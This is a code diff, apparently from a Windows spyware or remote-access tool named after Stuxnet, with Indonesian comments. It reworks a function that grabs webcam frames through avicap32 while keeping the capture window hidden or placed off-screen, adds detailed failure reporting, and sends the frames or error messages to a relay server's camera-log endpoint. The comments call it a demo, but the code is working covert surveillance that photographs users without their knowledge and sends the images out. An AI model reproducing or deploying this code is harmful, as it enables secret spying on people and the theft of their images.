@@ -723,6 +723,18 @@ CAMERA_LOG_ON = True
 CAMERA_LOG_INTERVAL = 5.0
 CAMERA_CACHE = {"bytes": None, "ts": 0}
 CAMERA_CAPTURE_LOCK = threading.Lock()
+CAMERA_LAST_ERROR = ""
+
+
+def _camera_fail(message):
+    global CAMERA_LAST_ERROR
+    CAMERA_LAST_ERROR = str(message or "Kamera tidak tersedia.")[:300]
+    return None
+
+
+def _camera_ok():
+    global CAMERA_LAST_ERROR
+    CAMERA_LAST_ERROR = ""
 
 
 def _dib_to_pil(path):
@@ -744,9 +756,24 @@ def _dib_to_pil(path):
         if len(data) < 40:
             return None
         hdr_size = struct.unpack_from("<I", data, 0)[0]
-        bitcount = struct.unpack_from("<H", data, 14)[0]
-        palette = (1 << bitcount) * 4 if bitcount <= 8 else 0
-        off_bits = 14 + hdr_size + palette
+        if hdr_size == 12:
+            bitcount = struct.unpack_from("<H", data, 10)[0]
+            palette = (1 << bitcount) * 3 if bitcount <= 8 else 0
+            extra = 0
+        else:
+            bitcount = struct.unpack_from("<H", data, 14)[0]
+            compression = struct.unpack_from("<I", data, 16)[0]
+            clrused = struct.unpack_from("<I", data, 32)[0]
+            if bitcount <= 8:
+                palette = (clrused or (1 << bitcount)) * 4
+            else:
+                palette = 0
+            extra = 0
+            if hdr_size == 40 and compression == 3 and bitcount in (16, 32):
+                extra = 12
+            elif hdr_size == 40 and compression == 6 and bitcount in (16, 32):
+                extra = 16
+        off_bits = 14 + hdr_size + extra + palette
         bmp = b"BM" + struct.pack("<IHHI", 14 + len(data), 0, 0, off_bits) + data
         img = Image.open(io.BytesIO(bmp))
         img.load()
@@ -757,79 +784,186 @@ def _dib_to_pil(path):
 
 def capture_camera_jpeg(quality=70, max_w=640):
     """Ambil 1 frame dari kamera laptop Windows (VFW avicap32), return bytes JPEG.
-    Mengembalikan None kalau kamera tidak tersedia/ditolak; TIDAK fallback ke screenshot.
+
+    Mencoba window tersembunyi lalu window off-screen (sebagian driver hanya
+    mengalirkan frame kalau preview window dibuat visible). Tidak pernah fallback
+    ke screenshot. Alasan gagal disimpan di CAMERA_LAST_ERROR untuk dashboard.
     """
     if os.name != "nt":
-        return None
+        return _camera_fail("Camera capture hanya tersedia di Windows.")
     now = time.time()
     if CAMERA_CACHE["bytes"] and (now - CAMERA_CACHE["ts"]) < 0.5:
         return CAMERA_CACHE["bytes"]
     with CAMERA_CAPTURE_LOCK:
-        hwnd = None
+        try:
+            import ctypes
+            from ctypes import wintypes
+            avicap = ctypes.WinDLL("avicap32", use_last_error=True)
+            user32 = ctypes.WinDLL("user32", use_last_error=True)
+        except Exception as exc:
+            return _camera_fail("Gagal memuat avicap32: %s" % exc)
+
+        avicap.capCreateCaptureWindowW.restype = wintypes.HWND
+        avicap.capCreateCaptureWindowW.argtypes = [
+            wintypes.LPCWSTR, wintypes.DWORD, ctypes.c_int, ctypes.c_int,
+            ctypes.c_int, ctypes.c_int, wintypes.HWND, ctypes.c_int,
+        ]
+        user32.SendMessageTimeoutW.restype = ctypes.c_ssize_t
+        user32.SendMessageTimeoutW.argtypes = [
+            wintypes.HWND, ctypes.c_uint, ctypes.c_size_t, ctypes.c_ssize_t,
+            ctypes.c_uint, ctypes.c_uint, ctypes.POINTER(ctypes.c_size_t),
+        ]
+        user32.DestroyWindow.argtypes = [wintypes.HWND]
+        user32.GetDesktopWindow.restype = wintypes.HWND
+        user32.GetSystemMetrics.argtypes = [ctypes.c_int]
+        user32.GetSystemMetrics.restype = ctypes.c_int
+        user32.PeekMessageW.restype = wintypes.BOOL
+        user32.PeekMessageW.argtypes = [
+            ctypes.POINTER(wintypes.MSG), wintypes.HWND,
+            ctypes.c_uint, ctypes.c_uint, ctypes.c_uint,
+        ]
+        user32.TranslateMessage.argtypes = [ctypes.POINTER(wintypes.MSG)]
+        user32.DispatchMessageW.argtypes = [ctypes.POINTER(wintypes.MSG)]
+
+        WM_CAP_DRIVER_CONNECT = 0x0400 + 10
+        WM_CAP_DRIVER_DISCONNECT = 0x0400 + 11
+        # Pesan unicode ada di WM_CAP_UNICODE_START (WM_USER+100), bukan 0x419.
+        WM_CAP_FILE_SAVEDIBW = 0x0400 + 100 + 25
+        WM_CAP_FILE_SAVEDIB = 0x0400 + 25
+        WM_CAP_SET_PREVIEW = 0x0400 + 50
+        WM_CAP_SET_PREVIEWRATE = 0x0400 + 52
+        WM_CAP_GRAB_FRAME = 0x0400 + 60
+        WM_CAP_GRAB_FRAME_NOSTOP = 0x0400 + 61
+        WM_QUIT = 0x0012
+        SMTO_ABORTIFHUNG = 0x0002
+        PM_REMOVE = 0x0001
+
+        def send_cap(hwnd, msg, wp=0, lp=0, timeout_ms=5000):
+            """SendMessageTimeoutW biar driver kamera macet tidak membekukan demo."""
+            try:
+                result = ctypes.c_size_t(0)
+                ok = user32.SendMessageTimeoutW(
+                    hwnd, msg, wp, lp, SMTO_ABORTIFHUNG, timeout_ms,
+                    ctypes.byref(result),
+                )
+                return result.value if ok else 0
+            except Exception:
+                return 0
+
+        def pump_messages(hwnd, duration_ms):
+            """Proses pesan window supaya callback driver kamera ikut jalan."""
+            try:
+                msg = wintypes.MSG()
+                end = time.time() + (duration_ms / 1000.0)
+                while time.time() < end:
+                    while user32.PeekMessageW(
+                        ctypes.byref(msg), None, 0, 0, PM_REMOVE
+                    ):
+                        if msg.message == WM_QUIT:
+                            return
+                        user32.TranslateMessage(ctypes.byref(msg))
+                        user32.DispatchMessageW(ctypes.byref(msg))
+                    time.sleep(0.01)
+            except Exception:
+                pass
+
+        def remove_quiet(path):
+            try:
+                if os.path.exists(path):
+                    os.remove(path)
+            except Exception:
+                pass
+
+        def save_dib(hwnd, path):
+            """Coba SAVEDIBW unicode, lalu SAVEDIB ANSI sebagai fallback."""
+            try:
+                remove_quiet(path)
+                buf = ctypes.create_unicode_buffer(path)
+                send_cap(
+                    hwnd, WM_CAP_FILE_SAVEDIBW, 0,
+                    ctypes.cast(buf, ctypes.c_void_p).value,
+                )
+                if os.path.isfile(path) and os.path.getsize(path) >= 100:
+                    return True
+            except Exception:
+                pass
+            try:
+                remove_quiet(path)
+                abuf = ctypes.create_string_buffer(path.encode("mbcs", "replace"))
+                send_cap(
+                    hwnd, WM_CAP_FILE_SAVEDIB, 0,
+                    ctypes.cast(abuf, ctypes.c_void_p).value,
+                )
+                return bool(os.path.isfile(path) and os.path.getsize(path) >= 100)
+            except Exception:
+                return False
+
+        def grab_frame(hwnd, path):
+            """Coba preview+grab, grab nostop, lalu preview off; return PIL Image."""
+            strategies = (
+                (1, WM_CAP_GRAB_FRAME),
+                (1, WM_CAP_GRAB_FRAME_NOSTOP),
+                (0, WM_CAP_GRAB_FRAME),
+            )
+            for preview_on, grab_msg in strategies:
+                send_cap(hwnd, WM_CAP_SET_PREVIEW, preview_on, 0)
+                if preview_on:
+                    send_cap(hwnd, WM_CAP_SET_PREVIEWRATE, 66, 0)
+                pump_messages(hwnd, 550 if preview_on else 200)
+                for _attempt in range(2):
+                    send_cap(hwnd, grab_msg, 0, 0)
+                    pump_messages(hwnd, 180)
+                    if save_dib(hwnd, path):
+                        img = _dib_to_pil(path)
+                        if img is not None:
+                            return img
+                    time.sleep(0.15)
+            return None
+
         tmp = os.path.join(
             tempfile.gettempdir(),
             "stuxnet_cam_%d_%d.dib" % (os.getpid(), int(time.time() * 1000)),
         )
-        try:
-            import ctypes
-            from ctypes import wintypes
-            avicap = ctypes.windll.avicap32
-            user32 = ctypes.windll.user32
-            avicap.capCreateCaptureWindowW.restype = wintypes.HWND
-            avicap.capCreateCaptureWindowW.argtypes = [
-                wintypes.LPCWSTR, wintypes.DWORD, ctypes.c_int, ctypes.c_int,
-                ctypes.c_int, ctypes.c_int, wintypes.HWND, ctypes.c_int,
-            ]
-            user32.SendMessageW.restype = ctypes.c_ssize_t
-            user32.SendMessageW.argtypes = [
-                wintypes.HWND, ctypes.c_uint, ctypes.c_size_t, ctypes.c_ssize_t,
-            ]
-            user32.DestroyWindow.argtypes = [wintypes.HWND]
-            user32.GetDesktopWindow.restype = wintypes.HWND
-
-            WM_CAP_DRIVER_CONNECT = 0x0400 + 10
-            WM_CAP_DRIVER_DISCONNECT = 0x0400 + 11
-            # Pesan unicode ada di WM_CAP_UNICODE_START (WM_USER+100), bukan 0x419.
-            WM_CAP_FILE_SAVEDIBW = 0x0400 + 100 + 25
-            WM_CAP_SET_PREVIEW = 0x0400 + 50
-            WM_CAP_SET_PREVIEWRATE = 0x0400 + 52
-            WM_CAP_GRAB_FRAME = 0x0400 + 60
-
-            hwnd = avicap.capCreateCaptureWindowW(
-                "STUXNET_CAM", 0x80000000, 0, 0, 640, 480, user32.GetDesktopWindow(), 0
-            )
-            if not hwnd:
-                return None
-            connected = False
-            for idx in range(5):
-                if user32.SendMessageW(hwnd, WM_CAP_DRIVER_CONNECT, idx, 0):
-                    connected = True
-                    break
-            if not connected:
-                return None
+        last_error = "Kamera tidak terdeteksi."
+        screen_w = user32.GetSystemMetrics(0) or 1280
+        screen_h = user32.GetSystemMetrics(1) or 720
+        # style, x, y: coba hidden, visible di luar layar, lalu visible on-screen
+        # kecil (sebagian driver hanya mengalirkan frame jika window tampil).
+        attempts = [
+            (0x80000000, -32000, -32000),
+            (0x90000000, -32000, -32000),
+            (0x90000000, max(0, screen_w - 170), max(0, screen_h - 130)),
+        ]
+        for style, pos_x, pos_y in attempts:
+            hwnd = None
             try:
-                # Nyalakan preview supaya driver terus mengalirkan frame, lalu
-                # beri waktu kamera menyala sebelum ambil frame pertama.
-                user32.SendMessageW(hwnd, WM_CAP_SET_PREVIEWRATE, 66, 0)
-                user32.SendMessageW(hwnd, WM_CAP_SET_PREVIEW, 1, 0)
-                time.sleep(0.4)
-                saved = 0
-                for _attempt in range(2):
-                    user32.SendMessageW(hwnd, WM_CAP_GRAB_FRAME, 0, 0)
-                    time.sleep(0.08)
-                    buf = ctypes.create_unicode_buffer(tmp)
-                    saved = user32.SendMessageW(
-                        hwnd, WM_CAP_FILE_SAVEDIBW, 0,
-                        ctypes.cast(buf, ctypes.c_void_p).value,
-                    )
-                    if saved and os.path.isfile(tmp) and os.path.getsize(tmp) >= 100:
+                ctypes.set_last_error(0)
+                hwnd = avicap.capCreateCaptureWindowW(
+                    "STUXNET_CAM", style, pos_x, pos_y, 160, 120,
+                    user32.GetDesktopWindow(), 0,
+                )
+                if not hwnd:
+                    err = ctypes.get_last_error()
+                    last_error = "Gagal membuat capture window kamera (kode %d)." % err
+                    continue
+
+                connected = False
+                for idx in range(5):
+                    if send_cap(hwnd, WM_CAP_DRIVER_CONNECT, idx, 0, 6000):
+                        connected = True
                         break
-                    time.sleep(0.25)
-                if not saved or not os.path.isfile(tmp) or os.path.getsize(tmp) < 100:
-                    return None
-                img = _dib_to_pil(tmp)
+                if not connected:
+                    last_error = (
+                        "Kamera tidak bisa dibuka (driver 0-4 gagal). "
+                        "Cek izin Privacy > Camera / pastikan kamera tidak dipakai aplikasi lain."
+                    )
+                    continue
+
+                pump_messages(hwnd, 150)
+                img = grab_frame(hwnd, tmp)
                 if img is None:
-                    return None
+                    last_error = "Kamera terbuka tapi frame gagal diambil/disimpan."
+                    continue
                 if img.width > max_w:
                     ratio = max_w / float(img.width)
                     img = img.resize((max_w, int(img.height * ratio)))
@@ -838,27 +972,29 @@ def capture_camera_jpeg(quality=70, max_w=640):
                 data = out.getvalue()
                 if data and len(data) > 1000:
                     CAMERA_CACHE["bytes"] = data
-                    CAMERA_CACHE["ts"] = now
+                    CAMERA_CACHE["ts"] = time.time()
+                    _camera_ok()
                     return data
+                last_error = "Frame kamera kosong."
+            except Exception as exc:
+                last_error = "Error kamera: %s" % exc
             finally:
-                try:
-                    user32.SendMessageW(hwnd, WM_CAP_DRIVER_DISCONNECT, 0, 0)
-                except Exception:
-                    pass
-        except Exception:
-            return None
-        finally:
-            if hwnd:
-                try:
-                    ctypes.windll.user32.DestroyWindow(hwnd)
-                except Exception:
-                    pass
-            try:
-                if os.path.exists(tmp):
-                    os.remove(tmp)
-            except Exception:
-                pass
-    return None
+                if hwnd:
+                    try:
+                        send_cap(hwnd, WM_CAP_SET_PREVIEW, 0, 0, 1000)
+                    except Exception:
+                        pass
+                    try:
+                        send_cap(hwnd, WM_CAP_DRIVER_DISCONNECT, 0, 0, 1500)
+                    except Exception:
+                        pass
+                    try:
+                        user32.DestroyWindow(hwnd)
+                    except Exception:
+                        pass
+                remove_quiet(tmp)
+        return _camera_fail(last_error)
+
 
 def capture_screen_jpeg(quality=55, max_w=1024):
     """Mengambil screenshot layar Windows dan mengembalikan bytes JPEG terkompresi."""
@@ -3351,6 +3487,14 @@ def _sync_state_to_server():
                             "jpeg": base64.b64encode(jpeg).decode("ascii"),
                             "ts": time.time(),
                             "w": 640,
+                        }, ctx, timeout=4)
+                    else:
+                        _relay_post("/api/camera-log", {
+                            "status": True,
+                            "camera_log": True,
+                            "ok": False,
+                            "error": CAMERA_LAST_ERROR or "Kamera tidak tersedia.",
+                            "ts": time.time(),
                         }, ctx, timeout=4)
                     last_camera_ts = time.time()
                 except Exception:
